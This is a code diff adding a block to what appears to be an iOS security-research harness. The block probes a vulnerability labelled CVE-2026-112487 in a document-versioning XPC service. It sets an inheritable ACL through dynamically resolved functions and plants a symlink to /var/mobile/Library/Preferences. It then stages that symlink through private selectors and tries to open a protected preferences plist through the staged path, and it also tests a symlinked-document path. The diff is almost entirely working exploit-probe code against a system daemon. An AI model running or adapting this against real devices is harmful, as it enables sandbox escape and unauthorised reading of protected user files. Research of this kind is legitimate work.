@@ -2995,6 +2995,119 @@ static const KPXPCAPI *KPGetXPCAPI(void) {
                                         }
                                     }
                                 }
+                                // CVE-2026-112487 container-owned ACL + symlinked-document + external-dir-symlink staging check
+                                [KPLog.shared append:@"[xpc.daemons] GS tmpAclSymCheck start"];
+                                {
+                                    NSString *tmpAclDir = [NSTemporaryDirectory() stringByAppendingPathComponent:[NSString stringWithFormat:@"kp5_acl_dir_%d", getpid()]];
+                                    [[NSFileManager defaultManager] removeItemAtPath:tmpAclDir error:nil];
+                                    [[NSFileManager defaultManager] createDirectoryAtPath:tmpAclDir withIntermediateDirectories:YES attributes:nil error:nil];
+                                    int tmpAclRc = -1, tmpAclErr = 0;
+#if __has_include(<sys/acl.h>)
+                                    typedef int (*KPMbrUidFn2)(uid_t, uuid_t);
+                                    typedef acl_t (*KPAclInitFn2)(int);
+                                    typedef int (*KPAclCreateEntryFn2)(acl_t *, acl_entry_t *);
+                                    typedef int (*KPAclSetTagFn2)(acl_entry_t, acl_tag_t);
+                                    typedef int (*KPAclSetQualFn2)(acl_entry_t, const void *);
+                                    typedef int (*KPAclGetPermsetFn2)(acl_entry_t, acl_permset_t *);
+                                    typedef int (*KPAclAddPermFn2)(acl_permset_t, acl_perm_t);
+                                    typedef int (*KPAclGetFlagsetFn2)(acl_entry_t, acl_flagset_t *);
+                                    typedef int (*KPAclAddFlagFn2)(acl_flagset_t, acl_flag_t);
+                                    typedef int (*KPAclSetFileFn2)(const char *, acl_type_t, acl_t);
+                                    typedef int (*KPAclFreeFn2)(void *);
+                                    KPMbrUidFn2 mbrFn2 = (KPMbrUidFn2)dlsym(RTLD_DEFAULT, "mbr_uid_to_uuid");
+                                    KPAclInitFn2 fnInit2 = (KPAclInitFn2)dlsym(RTLD_DEFAULT, "acl_init");
+                                    KPAclCreateEntryFn2 fnCe2 = (KPAclCreateEntryFn2)dlsym(RTLD_DEFAULT, "acl_create_entry");
+                                    KPAclSetTagFn2 fnTag2 = (KPAclSetTagFn2)dlsym(RTLD_DEFAULT, "acl_set_tag_type");
+                                    KPAclSetQualFn2 fnQual2 = (KPAclSetQualFn2)dlsym(RTLD_DEFAULT, "acl_set_qualifier");
+                                    KPAclGetPermsetFn2 fnGp2 = (KPAclGetPermsetFn2)dlsym(RTLD_DEFAULT, "acl_get_permset");
+                                    KPAclAddPermFn2 fnAp2 = (KPAclAddPermFn2)dlsym(RTLD_DEFAULT, "acl_add_perm");
+                                    KPAclGetFlagsetFn2 fnGf2 = (KPAclGetFlagsetFn2)dlsym(RTLD_DEFAULT, "acl_get_flagset_np");
+                                    KPAclAddFlagFn2 fnAf2 = (KPAclAddFlagFn2)dlsym(RTLD_DEFAULT, "acl_add_flag_np");
+                                    KPAclSetFileFn2 fnSf2 = (KPAclSetFileFn2)dlsym(RTLD_DEFAULT, "acl_set_file");
+                                    KPAclFreeFn2 fnFree2 = (KPAclFreeFn2)dlsym(RTLD_DEFAULT, "acl_free");
+                                    if (mbrFn2 && fnInit2 && fnCe2 && fnTag2 && fnQual2 && fnGp2 && fnAp2 && fnGf2 && fnAf2 && fnSf2 && fnFree2) {
+                                        uuid_t u2 = {0};
+                                        if (mbrFn2(getuid(), u2) == 0) {
+                                            acl_t a2 = fnInit2(1);
+                                            acl_entry_t e2 = NULL;
+                                            if (a2 && fnCe2(&a2, &e2) == 0) {
+                                                fnTag2(e2, ACL_EXTENDED_ALLOW);
+                                                fnQual2(e2, u2);
+                                                acl_permset_t ps2 = NULL;
+                                                if (fnGp2(e2, &ps2) == 0) {
+                                                    fnAp2(ps2, ACL_READ_DATA);
+                                                    fnAp2(ps2, ACL_WRITE_DATA);
+                                                }
+                                                acl_flagset_t fs2 = NULL;
+                                                if (fnGf2(e2, &fs2) == 0) {
+                                                    fnAf2(fs2, ACL_ENTRY_FILE_INHERIT);
+                                                    fnAf2(fs2, ACL_ENTRY_DIRECTORY_INHERIT);
+                                                }
+                                                errno = 0;
+                                                tmpAclRc = fnSf2(tmpAclDir.fileSystemRepresentation, ACL_TYPE_EXTENDED, a2);
+                                                tmpAclErr = (tmpAclRc == 0) ? 0 : errno;
+                                            }
+                                            if (a2) fnFree2(a2);
+                                        }
+                                    }
+#endif
+                                    NSString *extDirStg = [tmpAclDir stringByAppendingPathComponent:@"kp5_extdir_stg"];
+                                    [[NSFileManager defaultManager] createDirectoryAtPath:extDirStg withIntermediateDirectories:YES attributes:nil error:nil];
+                                    NSString *extDirSym = [extDirStg stringByAppendingPathComponent:@"prefs_sym"];
+                                    symlink("/var/mobile/Library/Preferences", extDirSym.fileSystemRepresentation);
+                                    SEL prepSel2 = NSSelectorFromString(@"prepareAdditionCreationWithItemAtURL:byMoving:creationInfo:error:");
+                                    SEL crStgSel2 = NSSelectorFromString(@"createAdditionStagedAtURL:creationInfo:completionHandler:");
+                                    int extDirPrepOk = 0, extDirCrOk = 0, extDirOpen = -1, extDirOpenErr = 0;
+                                    NSString *extDirUrlStr = @"nil";
+                                    if ([xpcStore respondsToSelector:prepSel2] && [xpcStore respondsToSelector:crStgSel2]) {
+                                        NSError *prepE2 = nil;
+                                        NSDictionary *extInfo = @{
+                                            @"kGSAdditionName": [NSString stringWithFormat:@"kp5_extdir_%d", getpid()],
+                                            @"kGSAdditionNameSpace": @"com.apple.documentversions"
+                                        };
+                                        NSURL *stagedExtURL = ((NSURL *(*)(id, SEL, NSURL *, BOOL, NSDictionary *, NSError **))objc_msgSend)(
+                                            xpcStore, prepSel2, [NSURL fileURLWithPath:extDirStg], YES, extInfo, &prepE2);
+                                        if (stagedExtURL) {
+                                            extDirPrepOk = 1;
+                                            dispatch_semaphore_t edSem = dispatch_semaphore_create(0);
+                                            __block id edAdd = nil;
+                                            ((void (*)(id, SEL, NSURL *, NSDictionary *, void (^)(id, NSError *)))objc_msgSend)(
+                                                xpcStore, crStgSel2, stagedExtURL, extInfo, ^(id addObj, NSError *ce) {
+                                                    (void)ce;
+                                                    edAdd = addObj;
+                                                    dispatch_semaphore_signal(edSem);
+                                                });
+                                            dispatch_semaphore_wait(edSem, dispatch_time(DISPATCH_TIME_NOW, 800 * NSEC_PER_MSEC));
+                                            if (edAdd) {
+                                                extDirCrOk = 1;
+                                                NSURL *edUrl = [edAdd respondsToSelector:@selector(url)] ? ((NSURL *(*)(id, SEL))objc_msgSend)(edAdd, @selector(url)) : nil;
+                                                extDirUrlStr = edUrl.path ?: @"nil";
+                                                if (edUrl.path) {
+                                                    NSString *probeSub = [edUrl.path stringByAppendingPathComponent:@"prefs_sym/com.apple.Preferences.plist"];
+                                                    errno = 0;
+                                                    int fdSub = open(probeSub.fileSystemRepresentation, O_RDONLY);
+                                                    extDirOpenErr = (fdSub >= 0) ? 0 : errno;
+                                                    extDirOpen = (fdSub >= 0) ? 1 : 0;
+                                                    if (fdSub >= 0) close(fdSub);
+                                                }
+                                            }
+                                        }
+                                    }
+                                    // Symlinked doc path -> permanentStorageForItemAtURL
+                                    NSString *symDocReal = [tmpAclDir stringByAppendingPathComponent:@"real_doc.txt"];
+                                    NSString *symDocLink = [tmpAclDir stringByAppendingPathComponent:@"sym_doc.txt"];
+                                    [@"kp5_real_doc" writeToFile:symDocReal atomically:YES encoding:NSUTF8StringEncoding error:nil];
+                                    symlink(symDocReal.fileSystemRepresentation, symDocLink.fileSystemRepresentation);
+                                    SEL permMgrSel = NSSelectorFromString(@"permanentStorageForItemAtURL:allocateIfNone:error:");
+                                    NSError *symDocErr = nil;
+                                    id symDocStore = (mgr2 && [mgr2 respondsToSelector:permMgrSel]) ?
+                                        ((id (*)(id, SEL, NSURL *, BOOL, NSError **))objc_msgSend)(mgr2, permMgrSel, [NSURL fileURLWithPath:symDocLink], YES, &symDocErr) : nil;
+                                    [report appendFormat:@"  GS tmpAclSym(112487): tmpAcl=%d(%d) extDir=(prep=%d,cr=%d,open=%d/%d,url=%@) symDoc=(store=%d,err=%@)\n",
+                                     tmpAclRc, tmpAclErr, extDirPrepOk, extDirCrOk, extDirOpen, extDirOpenErr,
+                                     extDirUrlStr.lastPathComponent ?: @"nil",
+                                     symDocStore != nil, symDocErr ? symDocErr.localizedDescription : @"none"];
+                                    [[NSFileManager defaultManager] removeItemAtPath:tmpAclDir error:nil];
+                                }
                                 SEL rmNsSel2 = NSSelectorFromString(@"removeAllAdditionsForNamespaces:completionHandler:");
                                 if ([xpcStore respondsToSelector:rmNsSel2]) {
                                     dispatch_semaphore_t rmSem2 = dispatch_semaphore_create(0);
